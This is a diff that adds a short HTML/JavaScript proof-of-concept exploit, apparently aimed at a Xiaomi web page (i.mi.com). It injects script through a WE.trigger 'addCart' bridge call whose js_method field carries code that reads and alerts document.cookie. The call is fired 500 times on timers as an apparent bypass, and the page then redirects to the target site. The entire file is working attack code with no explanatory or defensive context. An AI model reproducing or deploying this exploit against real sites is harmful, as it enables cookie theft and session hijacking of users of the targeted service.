@@ -1,0 +1,15 @@
+<script>
+    function exp() {
+        var payload = 'if(document.domain.includes(\'mi\')){alert(document.cookie)}';
+        WE.trigger("addCart", JSON.stringify({ js_method: payload }));
+    }
+
+    function bypass() {
+        for (var i = 0; i < 500; i++) {
+            setTimeout(exp, 50 + i);
+        }
+    }
+
+    bypass();
+    location.href = "https://i.mi.com/";
+</script>
